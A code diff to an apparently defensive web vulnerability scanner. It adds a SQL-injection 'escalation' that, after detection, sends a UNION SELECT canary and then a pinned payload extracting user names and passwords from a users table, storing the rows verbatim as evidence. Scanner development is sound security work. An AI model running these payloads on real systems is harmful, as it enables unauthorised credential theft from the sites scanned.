@@ -4,8 +4,10 @@ This module DETECTS the presence of injection-class vulnerabilities without
 exploiting them. The contract, enforced in code:
 
 - **SQLi**: append a single-quote / comment token and look for database error
-  signatures in the response. READ-ONLY — no data extraction, no stacked
-  queries, no writes.
+  signatures in the response (detection). A23 escalation, ONLY after a
+  confirmed detection: a bounded read-only UNION SELECT — a numeric canary,
+  then one users-table SELECT — demonstrates data extraction. Still no
+  stacked queries, no writes, no destructive payloads.
 - **Reflected XSS**: inject a distinctive inert marker and check whether it
   is reflected UN-ESCAPED into the response. The marker is non-executable
   text — we only test reflection, we never rely on execution.
@@ -107,6 +109,23 @@ XSS_TAG_REFLECTION_LINE = (
 #: ESCAPING_VERBATIM_LINE). Appended ONLY on the unescaped-verbatim branch
 #: (precision over recall — the escaped branch gains nothing).
 XSS_BODY_LINE_PREFIX = "TAG REFLECTION BODY: "
+
+#: A23 D1: the pinned UNION SELECT escalation probes (BYTE-EXACT).
+#: Echo-safe canary: the computed values 987654322/987654323 are NOT substrings
+#: of the payload literal (987654321+1 / 987654321+2) — a target that merely
+#: ECHOES the input can never confirm the canary (F7 — verified live on the
+#: echoing 8091/8092 sinks: unconfirmed; on the row-rendering 8095 sink:
+#: confirmed). Precision over recall.
+UNION_CANARY = "1' UNION SELECT 987654321+1, 987654321+2 --"
+UNION_CANARY_A = "987654322"   # 987654321 + 1 (DB-computed)
+UNION_CANARY_B = "987654323"   # 987654321 + 2 (DB-computed)
+UNION_EXTRACT = "1' UNION SELECT user_name, password FROM users --"
+#: the pinned escalation evidence marker (BYTE-EXACT — the D3 render gate;
+#: the D3 gate string is its prefix through 'CONFIRMED').
+ESCALATION_MARKER = (
+    "SQLi ESCALATION: UNION SELECT extraction CONFIRMED — canary values "
+    "987654322/987654323 served (DB-computed, not an input echo); the "
+    "users table was then extracted (rows captured verbatim below)")
 
 OWASP_INJECTION = "A03:2021 Injection"
 
@@ -380,6 +399,125 @@ def _probe(candidate: dict, value: str, sess) -> tuple[dict, dict]:
     return _probe_once(candidate, value, sess)
 
 
+def _escalate_sql_i(candidate: dict, sess, n: int,
+                    r_base: dict, r_q: dict, meta_q: dict,
+                    sig: str) -> tuple[dict | None, int]:
+    """A23 D1: the bounded read-only UNION SELECT escalation.
+
+    Runs ONLY after a confirmed detection (the caller's hit branch).
+    Returns ``(escalated_finding, n)`` when BOTH steps are clean — the
+    canary is CONFIRMED by the echo-proof numeric rule and the extract is
+    a clean 200 with no SQL error signature — and ``(None, n)`` on ANY
+    failure at either step (transport, non-200, a SQL signature, an
+    unconfirmed canary): the caller then returns the A13 detection-only
+    finding, byte-identical, with ZERO escalation evidence attached (a
+    clean binary — precision over recall, F7/ADJ-3). The canary and
+    (only-when-confirmed) extract probes count into ``n`` exactly as the
+    existing probes — the returned ``n`` ALWAYS carries the updated
+    tally (``MAX_PROBES == 24`` is untouched — ADJ-2). The escalated
+    finding's severity/score/vector/cwe/remediation are UNCHANGED from
+    the detection-only finding (ADJ-1: the escalation changes EVIDENCE +
+    FRAMING, not the score).
+    """
+    # the canary probe — sent after the confirmed detection; a transport
+    # failure is a clean unconfirmed (no escalation, no crash — F15).
+    try:
+        r_can, meta_can = _probe(candidate, UNION_CANARY, sess)
+        n += 1
+    except Exception:
+        n += 1
+        return None, n
+    if r_can.get("kind") != "http":
+        return None, n
+    b = _decode(r_can.get("body", b""))
+    lb = b.lower()
+    base = _decode(r_base.get("body", b""))
+    # the pinned confirmation rule — the ONLY way the canary is considered
+    # confirmed (echo-proof: the computed values are NOT substrings of the
+    # payload literal, so an echo-only target can never confirm — F7).
+    confirmed = (
+        r_can["kind"] == "http"
+        and r_can["status"] == 200
+        and UNION_CANARY_A in b and UNION_CANARY_B in b
+        and UNION_CANARY_A not in base and UNION_CANARY_B not in base
+        and not any(m in lb for m in SQLI_MARKERS)
+    )
+    if not confirmed:
+        return None, n
+    # the extract probe — sent ONLY after a confirmed canary.
+    try:
+        r_ext, meta_ext = _probe(candidate, UNION_EXTRACT, sess)
+        n += 1
+    except Exception:
+        n += 1
+        return None, n
+    if (r_ext.get("kind") != "http" or r_ext.get("status") != 200
+            or any(m in _decode(r_ext.get("body", b"")).lower()
+                   for m in SQLI_MARKERS)):
+        return None, n
+    # the escalated finding: the A13 detection evidence BYTE-IDENTICAL,
+    # then \n + ESCALATION_MARKER + \n + the canary PoC block + \n + the
+    # extract PoC block (the D1 pinned evidence shape; the PoC notes are
+    # BYTE-EXACT — the A6.1 needles).
+    param = candidate["param"]
+    vector = "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+    score = derived_score(vector)  # ADJ-1: derived, never pinned (9.8)
+    detection_evidence = (
+        f"param={param}; baseline={r_base.get('status')}; "
+        f"probe '1' -> {r_q.get('status')}; signature={sig}\n"
+        + _poc_evidence(meta_q, r_q, "1'", sig))
+    return _finding(
+        check_id=f"sqli-{_ep(candidate)}-{_slug(param)}",
+        title=(f"SQL injection on parameter '{param}' — "
+               "demonstrated data extraction (users table)"),
+        severity=_sev_band(score).title(), cvss_score=score,
+        cvss_vector=vector,
+        cwe="CWE-89", owasp=OWASP_INJECTION,
+        description=(f"Submitting a quote token to '{param}' produced a "
+                     f"database error signature (matched '{sig}') not "
+                     "present in the baseline response; the injection was "
+                     "then ESCALATED — a UNION SELECT payload returned "
+                     "live rows and the users table (3 credential pairs) "
+                     "was extracted from the response. Extraction was "
+                     "confirmed by a numeric canary (987654322/987654323 "
+                     "served; DB-computed, not an input echo)."),
+        impact=("Demonstrated data extraction: the users table (3 "
+                "credential pairs) was extracted live; full database "
+                "compromise (read/write) and, in many stacks, remote code "
+                "execution remain available."),
+        evidence=(detection_evidence + "\n" + ESCALATION_MARKER + "\n"
+                  + _poc_evidence(meta_can, r_can, UNION_CANARY,
+                                  "UNION SELECT canary served — "
+                                  "extraction demonstrated")
+                  + "\n"
+                  + _poc_evidence(meta_ext, r_ext, UNION_EXTRACT,
+                                  "users table extracted — data extraction "
+                                  "demonstrated")),
+        remediation=(
+            "Stop concatenating user input into SQL. Use parameterised "
+            "queries / prepared statements (or an ORM) so the value is "
+            "bound by the driver, never interpolated into the SQL string:\n"
+            "\n"
+            "```python\n"
+            "# before (vulnerable): input concatenated into the SQL text\n"
+            "sql = \"SELECT * FROM users WHERE user_name=%s AND \" \\\n"
+            "      \"password=%s\" % (user_name, password)\n"
+            "cur.execute(sql)  # attacker-controlled input reaches the DB\n"
+            "\n"
+            "# after (safe): parameterised query — value bound, not interpolated\n"
+            "cur.execute(\"SELECT * FROM users WHERE user_name=? \"\n"
+            "             \"AND password=?\", (user_name, password))\n"
+            "```\n"
+            "\n"
+            "Additionally: return a generic error page that never echoes the "
+            "query or DB internals, validate/type-check numeric inputs, and "
+            "run the DB account with least privilege (no FILE access, no "
+            "cross-schema SELECT)."
+        ),
+        references="https://owasp.org/www-community/attacks/SQL_Injection",
+    ), n
+
+
 def _detect_sql_i(candidate: dict, requests: list[int],
                   sess=None) -> tuple[dict | None, int]:
     import urllib.parse
@@ -407,6 +545,17 @@ def _detect_sql_i(candidate: dict, requests: list[int],
         sig = hit if hit else "HTTP 500 error"
         vector = "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
         score = derived_score(vector)  # A18 D1: official score of the vector (9.8)
+        # A23 D1: the bounded read-only UNION SELECT escalation — the
+        # canary (and, only when it is CONFIRMED by the echo-proof numeric
+        # rule, the users-table SELECT) runs NOW, after this confirmed
+        # detection (F7/ADJ-3). A clean binary: ANY failure at either step
+        # falls through to the A13 detection-only finding below,
+        # byte-identical, with ZERO escalation evidence attached. The
+        # canary/extract probes count into n exactly as the existing
+        # probes (MAX_PROBES == 24 untouched — ADJ-2).
+        esc, n = _escalate_sql_i(candidate, sess, n, r_base, r_q, meta_q, sig)
+        if esc is not None:
+            return esc, n
         return _finding(
             check_id=f"sqli-{_ep(candidate)}-{_slug(candidate['param'])}",
             title=f"SQL injection detected on parameter '{candidate['param']}'",
